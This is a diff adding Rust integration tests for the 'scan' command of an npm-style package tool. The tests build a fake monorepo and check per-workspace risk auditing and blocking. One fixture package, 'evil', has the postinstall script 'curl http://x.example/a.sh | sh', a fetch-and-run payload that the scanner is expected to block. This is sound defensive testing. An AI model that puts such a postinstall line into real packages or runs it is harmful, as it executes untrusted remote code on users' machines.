@@ -1015,3 +1015,159 @@ fn with_deps_and_parallel_conflict() {
         .failure()
         .stderr(predicates::str::contains("cannot be used with"));
 }
+
+/// A workspace with dependencies laid out as npm installs them (no network):
+/// web uses left@1 (hoisted, with dep) and evil (postinstall curl | sh);
+/// api keeps its own left@2; the root has a tool; ui is a workspace package.
+fn installed_monorepo() -> TempDir {
+    let dir = TempDir::new().unwrap();
+    let root = dir.path();
+    write_json(
+        &root.join("package.json"),
+        json!({"name": "root", "private": true, "workspaces": ["apps/*", "packages/*"],
+               "devDependencies": {"tool": "1"}}),
+    );
+    write_json(
+        &root.join("apps/web/package.json"),
+        json!({"name": "web", "dependencies": {"left": "^1", "evil": "1", "@acme/ui": "*"}}),
+    );
+    write_json(
+        &root.join("apps/api/package.json"),
+        json!({"name": "api", "dependencies": {"left": "^2", "@acme/ui": "*"}}),
+    );
+    write_json(
+        &root.join("packages/ui/package.json"),
+        json!({"name": "@acme/ui", "version": "1.0.0"}),
+    );
+    let installed = |rel: &str, manifest: Value| {
+        write_json(&root.join(rel).join("package.json"), manifest);
+        fs::write(root.join(rel).join("index.js"), "module.exports = 1;\n").unwrap();
+    };
+    installed(
+        "node_modules/left",
+        json!({"name": "left", "version": "1.0.0", "dependencies": {"dep": "1"}}),
+    );
+    installed(
+        "node_modules/dep",
+        json!({"name": "dep", "version": "1.0.0"}),
+    );
+    installed(
+        "node_modules/tool",
+        json!({"name": "tool", "version": "1.0.0"}),
+    );
+    installed(
+        "node_modules/evil",
+        json!({"name": "evil", "version": "6.6.6",
+               "scripts": {"postinstall": "curl http://x.example/a.sh | sh"}}),
+    );
+    installed(
+        "apps/api/node_modules/left",
+        json!({"name": "left", "version": "2.0.0"}),
+    );
+    dir
+}
+
+fn member<'a>(report: &'a Value, name: &str) -> &'a Value {
+    report["workspace"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|m| m["name"] == name)
+        .unwrap_or_else(|| panic!("no member {name}: {report}"))
+}
+
+#[test]
+fn scan_recursive_audits_each_workspace_package() {
+    let dir = installed_monorepo();
+    let output = fnpm(dir.path())
+        .args(["scan", "-r", "--max-risk", "safe", "--json"])
+        .output()
+        .unwrap();
+    // evil's postinstall is above "safe": blocked, exit 2, report still printed.
+    assert_eq!(output.status.code(), Some(2), "{output:?}");
+    let report = stdout_json(&output);
+    assert_eq!(report["command"], "scan");
+    let mut audited: Vec<String> = report["packages"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|p| {
+            format!(
+                "{}@{}",
+                p["name"].as_str().unwrap(),
+                p["version"].as_str().unwrap()
+            )
+        })
+        .collect();
+    audited.sort();
+    // Two versions of left; the workspace package @acme/ui is not audited.
+    assert_eq!(
+        audited,
+        vec![
+            "dep@1.0.0",
+            "evil@6.6.6",
+            "left@1.0.0",
+            "left@2.0.0",
+            "tool@1.0.0"
+        ]
+    );
+    assert_eq!(member(&report, "root")["scanned"], 1);
+    assert_eq!(member(&report, "api")["scanned"], 1);
+    let web = member(&report, "web");
+    assert_eq!(web["dependencies"], 2);
+    assert_eq!(web["scanned"], 3);
+    assert_eq!(web["blocking"], json!(["evil@6.6.6"]));
+    assert_eq!(member(&report, "api")["blocking"], json!([]));
+    // Nothing written into the repository.
+    assert!(fs::read_dir(dir.path()).unwrap().all(|e| !e
+        .unwrap()
+        .file_name()
+        .to_string_lossy()
+        .starts_with("fnpm-scan-report")));
+}
+
+#[test]
+fn scan_filter_and_max_risk_gate_per_package() {
+    let dir = installed_monorepo();
+    // Only api: nothing above the policy.
+    let output = fnpm(dir.path())
+        .args(["scan", "--filter", "api", "--max-risk", "safe", "--json"])
+        .output()
+        .unwrap();
+    assert!(output.status.success(), "{output:?}");
+    let report = stdout_json(&output);
+    assert_eq!(
+        report["workspace"].as_array().unwrap().len(),
+        1,
+        "no root with --filter"
+    );
+
+    // web reaches evil: blocked, exit 2.
+    let output = fnpm(&dir.path().join("apps/web"))
+        .args(["scan", "--filter", ".", "--max-risk", "safe", "--json"])
+        .output()
+        .unwrap();
+    assert_eq!(output.status.code(), Some(2), "{output:?}");
+    let report = stdout_json(&output);
+    assert_eq!(report["summary"]["blocking"], json!(["evil@6.6.6"]));
+}
+
+#[test]
+fn scan_reports_dependencies_that_are_not_installed() {
+    let dir = installed_monorepo();
+    write_json(
+        &dir.path().join("apps/api/package.json"),
+        json!({"name": "api", "dependencies": {"left": "^2", "ghost": "1"}}),
+    );
+    let output = fnpm(dir.path())
+        .args(["scan", "--filter", "api", "--json"])
+        .output()
+        .unwrap();
+    assert!(output.status.success(), "{output:?}");
+    let report = stdout_json(&output);
+    assert_eq!(member(&report, "api")["not_installed"], json!(["ghost"]));
+    assert!(
+        report["warnings"].to_string().contains("not installed"),
+        "{report}"
+    );
+}
